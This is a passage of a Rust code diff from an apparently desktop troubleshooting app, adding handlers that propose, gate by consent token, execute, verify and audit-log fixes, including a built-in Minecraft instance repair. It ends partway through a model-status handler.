+/// like an instance (has `mods`, `saves`, `versions` or `options.txt`).
+pub fn minecraft_instance_from_evidence(evidence: &[String]) -> Option<String> {
+  evidence.iter().find_map(|line| {
+    let path = std::path::Path::new(line.trim());
+    if !path.is_absolute() {
+      return None;
+    }
+    let dir = path.ancestors().find(|a| {
+      a.file_name()
+        .and_then(|n| n.to_str())
+        .is_some_and(|n| n.eq_ignore_ascii_case("logs") || n.eq_ignore_ascii_case("crash-reports"))
+    })?;
+    let instance = dir.parent()?;
+    let looks_like_instance = ["mods", "saves", "versions", "options.txt"]
+      .iter()
+      .any(|m| instance.join(m).exists());
+    looks_like_instance.then(|| instance.display().to_string())
+  })
+}
+
+/// Diagnose a Minecraft instance with the native engine (blocking task).
+async fn diagnose_minecraft_instance(
+  instance_path: String,
+) -> Result<(justfixit_minecraft_core::DiagnosticReport, u64), String> {
+  tokio::task::spawn_blocking(move || {
+    use justfixit_minecraft_core::orchestrator::MinecraftDiagnostics;
+    use justfixit_minecraft_native::{NativeArchiveReader, NativeFileSystem};
+    let system_ram = total_memory_bytes();
+    let report = MinecraftDiagnostics::diagnose(
+      &instance_path,
+      system_ram,
+      &NativeFileSystem,
+      &NativeArchiveReader,
+    );
+    (report, system_ram)
+  })
+  .await
+  .map_err(|e| format!("minecraft diagnostic task failed: {e}"))
+}
+
+/// What the problem card shows for the built-in Minecraft repair.
+pub fn minecraft_proposal(
+  issue_id: &str,
+  report: &justfixit_minecraft_core::DiagnosticReport,
+) -> ai_fix::ProposedFix {
+  let steps = report
+    .issues
+    .iter()
+    .map(|issue| ai_fix::ProposedStep {
+      description: issue.description.clone(),
+      command_preview: Some("Built-in Minecraft repair".to_string()),
+      requires_admin: false,
+      delete_paths: vec![],
+    })
+    .collect();
+  let n = report.issues.len();
+  ai_fix::ProposedFix {
+    issue_id: issue_id.to_string(),
+    summary: format!(
+      "Repair your Minecraft instance ({n} problem{} found). Your instance is backed up first, so you can undo it.",
+      if n == 1 { "" } else { "s" }
+    ),
+    steps,
+    risk_level: ai_fix::RiskLevel::Low,
+    requires_admin: false,
+    diagnosis: format!("Built-in Minecraft repair for {}", report.instance_path),
+    confidence: 1.0,
+    source: "minecraft_native".to_string(),
+    jfx_package: None,
+  }
+}
+
+/// [`FixPlan::Minecraft`] for a Minecraft problem whose instance has issues
+/// the native engine finds; `None` otherwise (falls through to the AI path).
+async fn minecraft_fix_plan(problem: &ProblemParams, ctx: &FixContext<'_>) -> Option<FixPlan> {
+  let detect = ctx.minecraft_instance?;
+  if !is_minecraft_problem(problem) {
+    return None;
+  }
+  let Some(instance_path) = minecraft_instance_from_evidence(&problem.evidence).or_else(detect)
+  else {
+    info!(problem_id = %problem.problem_id, "fix plan: Minecraft problem but no instance found");
+    return None;
+  };
+  let report = match diagnose_minecraft_instance(instance_path.clone()).await {
+    Ok((report, _)) => report,
+    Err(e) => {
+      warn!(problem_id = %problem.problem_id, error = %e, "fix plan: Minecraft diagnosis failed");
+      return None;
+    }
+  };
+  if report.issues.is_empty() {
+    info!(problem_id = %problem.problem_id, instance_path = %instance_path, "fix plan: Minecraft instance has no issues the built-in repair handles");
+    return None;
+  }
+  info!(problem_id = %problem.problem_id, instance_path = %instance_path, issues = report.issues.len(), "fix plan: built-in Minecraft repair (local, no sign-in)");
+  Some(FixPlan::Minecraft {
+    proposal: minecraft_proposal(&problem.problem_id, &report),
+    instance_path,
+  })
+}
+
+fn remember_fix_plan(problem_id: &str, plan: &FixPlan) {
+  if let Ok(mut plans) = PENDING_FIX_PLANS.lock() {
+    plans.insert(problem_id.to_string(), plan.clone());
+  }
+}
+
+/// `propose_fix` core. Result fields: `issue_id`, `summary`, `steps`,
+/// `risk_level`, `requires_admin`, `diagnosis`, `confidence`, `consent_token`,
+/// plus `actionable` (bool), `no_fix_reason` (string|null), `source`
+/// ("jfx_package" | "ai" | "none") and `fix_package_id` (string|null).
+pub async fn propose_fix_dispatch(
+  problem: &ProblemParams,
+  ctx: &FixContext<'_>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let plan = resolve_fix_plan(problem, ctx).await;
+  remember_fix_plan(&problem.problem_id, &plan);
+
+  let (proposal, source, fix_package_id) = match &plan {
+    FixPlan::Package {
+      fix_package_id,
+      proposal,
+    } => (proposal, "jfx_package", Some(fix_package_id.clone())),
+    FixPlan::Ai(proposal) => (proposal, "ai", None),
+    FixPlan::Minecraft { proposal, .. } => (proposal, "minecraft_native", None),
+    FixPlan::NotActionable { reason } => {
+      return JsonRpcResponse::success(
+        id,
+        serde_json::json!({
+            "issue_id": problem.problem_id,
+            "summary": reason,
+            "steps": [],
+            "risk_level": ai_fix::RiskLevel::Low,
+            "requires_admin": false,
+            "diagnosis": "",
+            "confidence": 0.0,
+            "consent_token": serde_json::Value::Null,
+            "actionable": false,
+            "no_fix_reason": reason,
+            "source": "none",
+            "fix_package_id": serde_json::Value::Null,
+        }),
+      );
+    }
+  };
+
+  let consent_token = generate_consent_token();
+  if let Ok(mut map) = AI_CONSENT_TOKENS.lock() {
+    map.insert(problem.problem_id.clone(), consent_token.clone());
+  }
+  info!(
+      issue_id = %problem.problem_id,
+      jfx_package = fix_package_id.as_deref().unwrap_or("none"),
+      source,
+      confidence = proposal.confidence,
+      "JFX fix proposed"
+  );
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+        "issue_id": proposal.issue_id,
+        "summary": proposal.summary,
+        "steps": proposal.steps,
+        "risk_level": proposal.risk_level,
+        "requires_admin": proposal.requires_admin,
+        "diagnosis": proposal.diagnosis,
+        "confidence": proposal.confidence,
+        "consent_token": consent_token,
+        "actionable": true,
+        "no_fix_reason": serde_json::Value::Null,
+        "source": source,
+        "source_detail": proposal.source,
+        "fix_package_id": fix_package_id,
+    }),
+  )
+}
+
+/// Everything the production Fix It handlers need, resolved once per call.
+struct ProductionFixDeps {
+  router: std::sync::Arc<crate::routing::DiagnosticRouter>,
+  cache: Option<crate::cache::PackageCache>,
+  trusted_key_hex: Option<String>,
+  base_dir: Option<PathBuf>,
+}
+
+impl ProductionFixDeps {
+  fn resolve() -> Self {
+    let base_dir = dirs::home_dir().map(|h| h.join(".justfixit"));
+    Self {
+      router: shared_diagnostic_router(),
+      cache: base_dir
+        .as_deref()
+        .and_then(|dir| crate::cache::PackageCache::new(dir).ok()),
+      trusted_key_hex: justfixit_jfx::resolve_trusted_key(),
+      base_dir,
+    }
+  }
+
+  fn context(&self) -> FixContext<'_> {
+    FixContext {
+      router: &self.router,
+      cache: self.cache.as_ref(),
+      trusted_key_hex: self.trusted_key_hex.as_deref(),
+      base_dir: self.base_dir.as_deref(),
+      dry_run: false,
+      rescan: None,
+      minecraft_instance: Some(&detect_minecraft_instance),
+    }
+  }
+}
+
+/// Propose a fix for a scanned problem (see [`propose_fix_dispatch`]).
+async fn handle_propose_fix(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let Some(problem) = ProblemParams::from_params(params) else {
+    return JsonRpcResponse::error(id, INVALID_PARAMS, "problem_id is required");
+  };
+  info!(problem_id = %problem.problem_id, category = %problem.category, "proposing fix");
+  let deps = ProductionFixDeps::resolve();
+  propose_fix_dispatch(&problem, &deps.context(), id).await
+}
+
+/// How a fix was confirmed.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "snake_case")]
+pub enum Verification {
+  Passed,
+  Failed,
+  Pending,
+}
+
+/// A problem measured over the log window (ids issued by the log classifier)
+/// cannot clear seconds after a fix: the last hour still holds the old entries.
+pub fn is_log_window_issue(
+  problem_id: &str,
+  packages: &[crate::scanner::jfx_scanner::JfxDiagnosticPackage],
+) -> bool {
+  problem_id.starts_with("logerr-")
+    // App-log scanner ids (`applog-<app>-fatal|errors`): the log keeps the
+    // old crash lines after a fix, so a rescan can't clear them yet.
+    || problem_id.starts_with("applog-")
+    || crate::scanner::jfx_scanner::log_package_for_issue(problem_id, packages).is_some()
+}
+
+/// Verdict from a rescan: the fix failed only if the EXACT issue id is back.
+pub fn verification_from_rescan(
+  problem_id: &str,
+  rescan_issue_ids: &[String],
+) -> (Verification, &'static str) {
+  if rescan_issue_ids.iter().any(|found| found == problem_id) {
+    (Verification::Failed, STILL_DETECTED_NOTE)
+  } else {
+    (Verification::Passed, RESOLVED_NOTE)
+  }
+}
+
+async fn verify_fix(problem: &ProblemParams, ctx: &FixContext<'_>) -> (Verification, String) {
+  let packages =
+    crate::scanner::jfx_scanner::all_packages(&crate::scanner::jfx_scanner::diagnostics_dir());
+  if is_log_window_issue(&problem.problem_id, &packages) {
+    info!(problem_id = %problem.problem_id, "verification pending: log-window issue is rechecked on the next scan");
+    return (Verification::Pending, PENDING_NOTE.to_string());
+  }
+
+  let found = match ctx.rescan {
+    Some(rescan) => rescan(&problem.category),
+    None => {
+      info!(problem_id = %problem.problem_id, category = %problem.category, "waiting 3s before verification re-scan");
+      tokio::time::sleep(std::time::Duration::from_secs(3)).await;
+      let category = problem.category.clone();
+      let rescan = tokio::task::spawn_blocking(move || {
+        ScanEngine::scan(Some(crate::scanner::ScanCategory::from_str(&category)))
+      })
+      .await;
+      match rescan {
+        Ok(result) => result.issues.into_iter().map(|i| i.id).collect(),
+        Err(e) => {
+          warn!(problem_id = %problem.problem_id, error = %e, "verification re-scan failed");
+          return (
+            Verification::Pending,
+            "We couldn't re-check this right now. It will be checked again on the next scan."
+              .to_string(),
+          );
+        }
+      }
+    }
+  };
+
+  let (verdict, note) = verification_from_rescan(&problem.problem_id, &found);
+  info!(problem_id = %problem.problem_id, verification = ?verdict, "post-fix verification");
+  (verdict, note.to_string())
+}
+
+fn append_audit_record(file_name: &str, record: &serde_json::Value) {
+  let Some(home) = dirs::home_dir() else {
+    return;
+  };
+  let audit_dir = home.join(".justfixit").join("audit");
+  let _ = std::fs::create_dir_all(&audit_dir);
+  if let Ok(mut f) = std::fs::OpenOptions::new()
+    .create(true)
+    .append(true)
+    .open(audit_dir.join(file_name))
+  {
+    use std::io::Write;
+    let _ = writeln!(f, "{record}");
+  }
+}
+
+/// What ran, in the shape both fix paths report.
+struct FixRun {
+  success: bool,
+  steps_completed: usize,
+  steps_total: usize,
+  error: Option<String>,
+  snapshot_name: Option<String>,
+  changed_paths: Vec<String>,
+  rolled_back: bool,
+}
+
+async fn run_fix_plan(
+  plan: &FixPlan,
+  consent_token: &str,
+  ctx: &FixContext<'_>,
+) -> Result<FixRun, String> {
+  match plan {
+    FixPlan::NotActionable { reason } => Err(reason.clone()),
+    FixPlan::Ai(proposal) => {
+      if ctx.dry_run {
+        return Ok(FixRun {
+          success: true,
+          steps_completed: 0,
+          steps_total: proposal.steps.len(),
+          error: None,
+          snapshot_name: None,
+          changed_paths: Vec::new(),
+          rolled_back: false,
+        });
+      }
+      let outcome = ai_fix::execute_approved_fix(proposal, consent_token)
+        .await
+        .map_err(|e| format!("fix execution failed: {e}"))?;
+      Ok(FixRun {
+        success: outcome.success,
+        steps_completed: outcome.steps_completed,
+        steps_total: outcome.steps_total,
+        error: outcome.error,
+        snapshot_name: outcome.snapshot_name,
+        changed_paths: outcome.changed_paths,
+        rolled_back: false,
+      })
+    }
+    FixPlan::Minecraft { instance_path, .. } => {
+      // Consent was validated by the caller; the kill switch is checked here
+      // exactly as `minecraft_apply_fix` does.
+      let gates = crate::agent::executor::ExecutionGates::new(
+        ctx
+          .base_dir
+          .map(crate::safety::kill_switch::KillSwitch::new),
+        crate::agent::executor::ConsentGate::NotRequired,
+      );
+      gates.check().map_err(|e| e.to_string())?;
+      let (report, system_ram) = diagnose_minecraft_instance(instance_path.clone()).await?;
+      if report.issues.is_empty() {
+        return Ok(FixRun {
+          success: true,
+          steps_completed: 0,
+          steps_total: 0,
+          error: None,
+          snapshot_name: None,
+          changed_paths: Vec::new(),
+          rolled_back: false,
+        });
+      }
+      let issues_found = report.issues.len();
+      let run = run_minecraft_repair(
+        instance_path,
+        &report,
+        system_ram,
+        issues_found,
+        ctx.dry_run,
+        false,
+      )
+      .await?;
+      let failed = run.outcome.packages_failed;
+      let error = if failed > 0 {
+        Some(format!("{failed} repair step(s) failed"))
+      } else if run.outcome.fixed_nothing() {
+        Some("nothing was fixed: no missing dependency could be resolved".to_string())
+      } else {
+        None
+      };
+      Ok(FixRun {
+        success: run.outcome.all_succeeded(),
+        steps_completed: run.outcome.packages_succeeded,
+        steps_total: run.outcome.packages_attempted,
+        error,
+        snapshot_name: run.undo_handle,
+        changed_paths: run.outcome.changed_paths.clone(),
+        rolled_back: run.rolled_back,
+      })
+    }
+    FixPlan::Package { fix_package_id, .. } => {
+      let cache = ctx.cache.ok_or("package cache is not available")?;
+      let trusted_key_hex = ctx
+        .trusted_key_hex
+        .ok_or("no trust anchor available for certified packages")?;
+      let executor_pubkey = decode_pubkey_hex(trusted_key_hex)
+        .ok_or("trusted public key is not a valid 32-byte hex key")?;
+      let gates = crate::agent::executor::ExecutionGates::new(
+        ctx
+          .base_dir
+          .map(crate::safety::kill_switch::KillSwitch::new),
+        crate::agent::executor::ConsentGate::token(
+          consent_token.to_string(),
+          consent_token.to_string(),
+        ),
+      );
+      let outcome = crate::agent::fix_flow::execute_cached_package(
+        cache,
+        fix_package_id,
+        &crate::agent::fix_flow::TrustContext {
+          trusted_key_hex,
+          executor_pubkey: &executor_pubkey,
+        },
+        &gates,
+        ctx.dry_run,
+      )
+      .await
+      .map_err(|e| format!("fix execution failed: {e}"))?;
+      Ok(FixRun {
+        success: matches!(outcome.status, crate::ExecutionStatus::Success),
+        steps_completed: outcome.steps_completed as usize,
+        steps_total: outcome.steps_total as usize,
+        error: outcome.error,
+        snapshot_name: None,
+        changed_paths: outcome.changed_paths,
+        rolled_back: outcome.rolled_back,
+      })
+    }
+  }
+}
+
+/// `approve_and_execute_fix` core, after the consent token was validated.
+///
+/// Executes the plan the user was shown by `propose_fix` (or resolves it now
+/// for a caller that skipped propose). A non-actionable problem is a JSON-RPC
+/// error ([`NOT_ACTIONABLE`]) and nothing runs. The result carries
+/// `verification` ("passed" | "failed" | "pending") and `verification_note`.
+pub async fn approve_and_execute_fix_dispatch(
+  problem: &ProblemParams,
+  consent_token: &str,
+  ctx: &FixContext<'_>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let remembered = PENDING_FIX_PLANS
+    .lock()
+    .ok()
+    .and_then(|mut plans| plans.remove(&problem.problem_id));
+  let plan = match remembered {
+    Some(plan) => plan,
+    None => resolve_fix_plan(problem, ctx).await,
+  };
+
+  let (source, fix_package_id) = match &plan {
+    FixPlan::Package { fix_package_id, .. } => ("jfx_package", Some(fix_package_id.clone())),
+    FixPlan::Ai(_) => ("ai", None),
+    FixPlan::Minecraft { .. } => ("minecraft_native", None),
+    FixPlan::NotActionable { reason } => {
+      info!(problem_id = %problem.problem_id, "approve refused: problem has no safe fix — nothing executed");
+      return JsonRpcResponse::error(id, NOT_ACTIONABLE, reason.clone());
+    }
+  };
+  let jfx_package = fix_package_id.as_deref().unwrap_or("none");
+  info!(problem_id = %problem.problem_id, jfx_package, source, "fix execution started");
+
+  let run = match run_fix_plan(&plan, consent_token, ctx).await {
+    Ok(run) => run,
+    Err(message) => {
+      append_audit_record(
+        "outcomes.jsonl",
+        &serde_json::json!({
+            "timestamp": chrono::Utc::now().to_rfc3339(),
+            "issue_id": problem.problem_id,
+            "fix_summary": problem.title,
+            "source": source,
+            "fix_package_id": fix_package_id,
+            "success": false,
+            "steps_completed": 0,
+            "snapshot_name": serde_json::Value::Null,
+            "error": message,
+        }),
+      );
+      warn!(problem_id = %problem.problem_id, jfx_package, error = %message, "fix execution failed");
+      return JsonRpcResponse::error(id, INTERNAL_ERROR, message);
+    }
+  };
+
+  let (verification, verification_note) = if run.success {
+    verify_fix(problem, ctx).await
+  } else {
+    (
+      Verification::Failed,
+      "The fix did not complete, so nothing was confirmed.".to_string(),
+    )
+  };
+  let verified = verification == Verification::Passed;
+  info!(
+      problem_id = %problem.problem_id,
+      jfx_package,
+      outcome = if run.success { "success" } else { "failed" },
+      verification = ?verification,
+      "fix execution completed"
+  );
+
+  append_audit_record(
+    "outcomes.jsonl",
+    &serde_json::json!({
+        "timestamp": chrono::Utc::now().to_rfc3339(),
+        "issue_id": problem.problem_id,
+        "fix_summary": problem.title,
+        "source": source,
+        "fix_package_id": fix_package_id,
+        "success": run.success,
+        "steps_completed": run.steps_completed,
+        "snapshot_name": run.snapshot_name,
+        "verified": verified,
+        "verification": verification,
+        "verification_note": verification_note,
+        "error": run.error,
+    }),
+  );
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+        "issue_id": problem.problem_id,
+        "success": run.success,
+        "steps_completed": run.steps_completed,
+        "steps_total": run.steps_total,
+        "error": run.error,
+        "snapshot_name": run.snapshot_name,
+        "changed_paths": run.changed_paths,
+        "rolled_back": run.rolled_back,
+        "source": source,
+        "fix_package_id": fix_package_id,
+        "verified": verified,
+        "verification": verification,
+        "verification_note": verification_note,
+    }),
+  )
+}
+
+/// Execute the fix the user approved.
+///
+/// Params: the same problem fields as `propose_fix`, plus `consent_token`.
+async fn handle_approve_and_execute_fix(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let Some(problem) = ProblemParams::from_params(params) else {
+    return JsonRpcResponse::error(id, INVALID_PARAMS, "problem_id is required");
+  };
+  let problem_id = problem.problem_id.clone();
+
+  let consent_token = match params
+    .and_then(|p| p.get("consent_token"))
+    .and_then(|v| v.as_str())
+  {
+    Some(t) => t.to_string(),
+    None => return JsonRpcResponse::error(id, INVALID_PARAMS, "consent_token is required"),
+  };
+
+  // Reject before touching the consent store: a `problem_id` in the reserved
+  // internal namespace (e.g. `__rollback_consent__::...`) must never be used
+  // to consume a token minted for a different consent kind, and must never
+  // burn a pending internal token via a garbage-token probe. See
+  // `RESERVED_CONSENT_KEY_PREFIX` doc comment.
+  if problem_id.starts_with(RESERVED_CONSENT_KEY_PREFIX) {
+    warn!(
+      problem_id = %problem_id,
+      "rejected approve_and_execute_fix: problem_id uses reserved internal namespace"
+    );
+    return JsonRpcResponse::error(
+      id,
+      INVALID_PARAMS,
+      "problem_id must not start with the reserved '__' namespace prefix",
+    );
+  }
+
+  // Validate consent token against the stored random token (single-use).
+  // Uses constant-time comparison to prevent timing side-channel attacks.
+  let valid = AI_CONSENT_TOKENS
+    .lock()
+    .ok()
+    .and_then(|mut map| map.remove(&problem_id))
+    .map(|expected| {
+      use subtle::ConstantTimeEq;
+      expected.as_bytes().ct_eq(consent_token.as_bytes()).into()
+    })
+    .unwrap_or(false);
+  if !valid {
+    return JsonRpcResponse::error(id, INVALID_PARAMS, "invalid or expired consent token");
+  }
+
+  // ── Write consent to persistent audit log (~/.justfixit/audit/consent.jsonl) ──
+  {
+    use sha2::{Digest, Sha256};
+    let token_hash = format!("{:x}", Sha256::digest(consent_token.as_bytes()));
+    let fix_summary: String = problem.title.chars().take(200).collect();
+    let risk = params
+      .and_then(|p| p.get("risk_level"))
+      .and_then(|v| v.as_str())
+      .unwrap_or("unknown");
+    append_audit_record(
+      "consent.jsonl",
+      &serde_json::json!({
+          "timestamp": chrono::Utc::now().to_rfc3339(),
+          "issue_id": problem_id,
+          "fix_summary": fix_summary,
+          "risk_level": risk,
+          "consent_token_hash": token_hash,
+          "user_action": "approved",
+      }),
+    );
+    info!(problem_id = %problem_id, consent_type = "fix_it", "user consent received");
+  }
+
+  let deps = ProductionFixDeps::resolve();
+  approve_and_execute_fix_dispatch(&problem, &consent_token, &deps.context(), id).await
+}
+
+// ---------------------------------------------------------------------------
+// AGNT-03 hookup: generic discover_and_fix IPC command.
+// ---------------------------------------------------------------------------
+
+/// Decode a 64-char (32-byte) Ed25519 public key hex string into raw bytes.
+/// Returns `None` for any malformed / wrong-length input (fail-closed).
+fn decode_pubkey_hex(hex: &str) -> Option<[u8; 32]> {
+  let hex = hex.trim();
+  if hex.len() != 64 {
+    return None;
+  }
+  let mut out = [0u8; 32];
+  for (i, chunk) in hex.as_bytes().chunks_exact(2).enumerate() {
+    let hi = (chunk[0] as char).to_digit(16)?;
+    let lo = (chunk[1] as char).to_digit(16)?;
+    out[i] = ((hi << 4) | lo) as u8;
+  }
+  Some(out)
+}
+
+/// Map a [`crate::agent::fix_flow::FixFlowOutcome`] / error into a JSON-RPC
+/// response and run the generic flow. This is the package-agnostic core,
+/// exposed for tests so the gating (consent + kill switch + load-time
+/// SignatureGate) can be exercised deterministically with a seeded cache and
+/// index — exactly the same call the production handler makes.
+///
+/// Threads the same router / cache / trust / gate context as
+/// `fix_flow::diagnose_and_fix`, plus the JSON-RPC `id`, so the arg list mirrors
+/// that established signature rather than hiding it behind a struct.
+#[allow(clippy::too_many_arguments)]
+pub async fn discover_and_fix_dispatch(
+  router: &crate::routing::DiagnosticRouter,
+  cache: &crate::cache::PackageCache,
+  symptoms: &[String],
+  platform: &str,
+  trust: &crate::agent::fix_flow::TrustContext<'_>,
+  gates: &crate::agent::executor::ExecutionGates,
+  dry_run: bool,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  use crate::agent::executor::ExecutorError;
+  use crate::agent::fix_flow::{self, FixFlowError, FixFlowOutcome};
+
+  match fix_flow::diagnose_and_fix(router, cache, symptoms, platform, trust, gates, dry_run).await {
+    Ok(FixFlowOutcome::Executed {
+      fix_package_id,
+      decision,
+      outcome,
+    }) => {
+      let decision_json = serde_json::to_value(&decision).unwrap_or(serde_json::Value::Null);
+      let execution_json = serde_json::to_value(&outcome).unwrap_or(serde_json::Value::Null);
+      JsonRpcResponse::success(
+        id,
+        serde_json::json!({
+            "outcome": "executed",
+            "fix_package_id": fix_package_id,
+            "decision": decision_json,
+            "execution": execution_json,
+        }),
+      )
+    }
+    Ok(FixFlowOutcome::LlmFallback { decision }) => {
+      let decision_json = serde_json::to_value(&decision).unwrap_or(serde_json::Value::Null);
+      JsonRpcResponse::success(
+        id,
+        serde_json::json!({
+            "outcome": "llm_fallback",
+            "decision": decision_json,
+        }),
+      )
+    }
+    // Consent / kill-switch refusals are user-correctable -> INVALID_PARAMS.
+    Err(
+      e @ FixFlowError::Execution(
+        ExecutorError::ConsentInvalid | ExecutorError::KillSwitchEngaged(_),
+      ),
+    ) => {
+      warn!(error = %e, "discover_and_fix refused by gate");
+      JsonRpcResponse::error(id, INVALID_PARAMS, e.to_string())
+    }
+    // No trusted key / wrong-key package: fail-closed configuration / trust error.
+    Err(e @ (FixFlowError::NoTrustedKey | FixFlowError::SignatureRejected { .. })) => {
+      warn!(error = %e, "discover_and_fix rejected at trust boundary");
+      JsonRpcResponse::error(id, INVALID_PARAMS, e.to_string())
+    }
+    Err(e) => {
+      warn!(error = %e, "discover_and_fix failed");
+      JsonRpcResponse::error(id, INTERNAL_ERROR, e.to_string())
+    }
+  }
+}
+
+/// Generic certified-fix IPC command (AGNT-03 hookup).
+///
+/// Params: `{ "problem_id": str, "consent_token": str, "symptoms": [str],
+///            "platform"?: str, "dry_run"?: bool, "title"?, "risk_level"? }`.
+///
+/// Resolves the trust root via `justfixit_jfx::resolve_trusted_key` (env
+/// override > compiled-in channel default — same single resolver as the
+/// loader + executor), validates the consent token EXACTLY like
+/// `approve_and_execute_fix` (constant-time, single-use, audit-logged), threads
+/// the validated token into the executor consent gate, wires the on-disk kill
+/// switch, opens the production package cache, and runs the generic flow. No
+/// gate is bypassed at the IPC boundary.
+async fn handle_discover_and_fix(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let problem_id = match params
+    .and_then(|p| p.get("problem_id"))
+    .and_then(|v| v.as_str())
+  {
+    Some(pid) => pid.to_string(),
+    None => return JsonRpcResponse::error(id, INVALID_PARAMS, "problem_id is required"),
+  };
+
+  let consent_token = match params
+    .and_then(|p| p.get("consent_token"))
+    .and_then(|v| v.as_str())
+  {
+    Some(t) => t.to_string(),
+    None => return JsonRpcResponse::error(id, INVALID_PARAMS, "consent_token is required"),
+  };
+
+  // Reject before touching the consent store: a `problem_id` in the reserved
+  // internal namespace (e.g. `__rollback_consent__::...`) must never be used
+  // to consume a token minted for a different consent kind, and must never
+  // burn a pending internal token via a garbage-token probe. See
+  // `RESERVED_CONSENT_KEY_PREFIX` doc comment.
+  if problem_id.starts_with(RESERVED_CONSENT_KEY_PREFIX) {
+    warn!(
+      problem_id = %problem_id,
+      "rejected discover_and_fix: problem_id uses reserved internal namespace"
+    );
+    return JsonRpcResponse::error(
+      id,
+      INVALID_PARAMS,
+      "problem_id must not start with the reserved '__' namespace prefix",
+    );
+  }
+
+  // Validate consent against the stored single-use token (constant-time),
+  // mirroring `handle_approve_and_execute_fix` exactly.
+  let valid = AI_CONSENT_TOKENS
+    .lock()
+    .ok()
+    .and_then(|mut map| map.remove(&problem_id))
+    .map(|expected| {
+      use subtle::ConstantTimeEq;
+      expected.as_bytes().ct_eq(consent_token.as_bytes()).into()
+    })
+    .unwrap_or(false);
+  if !valid {
+    return JsonRpcResponse::error(id, INVALID_PARAMS, "invalid or expired consent token");
+  }
+
+  // ── Consent audit log (~/.justfixit/audit/consent.jsonl) ──
+  {
+    use sha2::{Digest, Sha256};
+    let token_hash = format!("{:x}", Sha256::digest(consent_token.as_bytes()));
+    let summary_raw = params
+      .and_then(|p| p.get("title"))
+      .and_then(|v| v.as_str())
+      .unwrap_or("discover_and_fix");
+    let fix_summary: String = summary_raw.chars().take(200).collect();
+    let risk = params
+      .and_then(|p| p.get("risk_level"))
+      .and_then(|v| v.as_str())
+      .unwrap_or("unknown");
+    let record = serde_json::json!({
+        "timestamp": chrono::Utc::now().to_rfc3339(),
+        "issue_id": problem_id,
+        "fix_summary": fix_summary,
+        "risk_level": risk,
+        "consent_token_hash": token_hash,
+        "user_action": "approved",
+        "command": "discover_and_fix",
+    });
+    if let Some(home) = dirs::home_dir() {
+      let audit_dir = home.join(".justfixit").join("audit");
+      let _ = std::fs::create_dir_all(&audit_dir);
+      let audit_file = audit_dir.join("consent.jsonl");
+      if let Ok(mut f) = std::fs::OpenOptions::new()
+        .create(true)
+        .append(true)
+        .open(&audit_file)
+      {
+        use std::io::Write;
+        let _ = writeln!(f, "{}", record);
+      }
+    }
+  }
+
+  // Resolve the trust root (env override > compiled-in default; fail-closed
+  // if nothing resolves or the value is malformed).
+  let trusted_hex = match justfixit_jfx::resolve_trusted_key() {
+    Some(h) => h,
+    None => {
+      // The resolver always falls back to a compiled-in default key (see
+      // `justfixit_jfx::resolve_trusted_key`), so reaching this branch is not
+      // a user-fixable misconfiguration — it means the binary was built
+      // without the compiled-in trust anchor.
+      return JsonRpcResponse::error(
+        id,
+        INVALID_PARAMS,
+        "no trust anchor available — build is missing the compiled-in trust anchor; this is a packaging defect",
+      );
+    }
+  };
+  let exec_pubkey = match decode_pubkey_hex(&trusted_hex) {
+    Some(k) => k,
+    None => {
+      return JsonRpcResponse::error(
+        id,
+        INVALID_PARAMS,
+        "trusted public key is not a valid 32-byte hex key",
+      );
+    }
+  };
+
+  // Symptoms: explicit array, else fall back to a description / title string.
+  let symptoms: Vec<String> = params
+    .and_then(|p| p.get("symptoms"))
+    .and_then(|v| v.as_array())
+    .map(|arr| {
+      arr
+        .iter()
+        .filter_map(|v| v.as_str().map(String::from))
+        .collect()
+    })
+    .unwrap_or_else(|| {
+      params
+        .and_then(|p| p.get("description").or_else(|| p.get("title")))
+        .and_then(|v| v.as_str())
+        .map(|s| vec![s.to_string()])
+        .unwrap_or_default()
+    });
+  if symptoms.is_empty() {
+    return JsonRpcResponse::error(
+      id,
+      INVALID_PARAMS,
+      "symptoms (or description/title) are required",
+    );
+  }
+
+  let platform = params
+    .and_then(|p| p.get("platform"))
+    .and_then(|v| v.as_str())
+    .map(String::from)
+    .unwrap_or_else(|| std::env::consts::OS.to_string());
+
+  let dry_run = params
+    .and_then(|p| p.get("dry_run"))
+    .and_then(|v| v.as_bool())
+    .unwrap_or(false);
+
+  let Some(home) = dirs::home_dir() else {
+    return JsonRpcResponse::error(id, INTERNAL_ERROR, "could not resolve home directory");
+  };
+  let base_dir = home.join(".justfixit");
+  let cache = match crate::cache::PackageCache::new(&base_dir) {
+    Ok(c) => c,
+    Err(e) => {
+      return JsonRpcResponse::error(id, INTERNAL_ERROR, format!("cache open failed: {e}"));
+    }
+  };
+
+  // Gates: kill switch (on-disk) + the validated consent token re-checked by
+  // the executor (defense in depth — strictly stronger than the AI path which
+  // passes NotRequired after its boundary check).
+  let gates = crate::agent::executor::ExecutionGates::new(
+    Some(crate::safety::kill_switch::KillSwitch::new(&base_dir)),
+    crate::agent::executor::ConsentGate::token(consent_token.clone(), consent_token),
+  );
+
+  let router = shared_diagnostic_router();
+
+  info!(problem_id = %problem_id, dry_run, "discover_and_fix: running generic certified-fix flow");
+
+  discover_and_fix_dispatch(
+    &router,
+    &cache,
+    &symptoms,
+    &platform,
+    &crate::agent::fix_flow::TrustContext {
+      trusted_key_hex: &trusted_hex,
+      executor_pubkey: &exec_pubkey,
+    },
+    &gates,
+    dry_run,
+    id,
+  )
+  .await
+}
+
+/// Check if the local LLM model is available.
+///
+/// Returns: { "available": bool, "model_name": "...", "size_mb": N,
+///            "ollama_running": bool, "tier": "standard" }
+async fn handle_get_model_status(id: serde_json::Value) -> JsonRpcResponse {
+  use crate::llm::LlmProvider; // trait methods: is_available, load, list_models
+  let profile = crate::hardware::detect_profile();
+  let specs = crate::models::downloader::models_for_tier(profile.tier);
+  let download_mb = crate::models::downloader::estimated_download_size_mb(profile.tier);
+
+  let primary = specs.first();
+  let model_name = primary
+    .map(|s| s.name.clone())
+    .unwrap_or_else(|| "none".to_string());
+  let ollama_tag = primary.and_then(|s| s.ollama_tag.clone());
+
+  // Check if Ollama is running
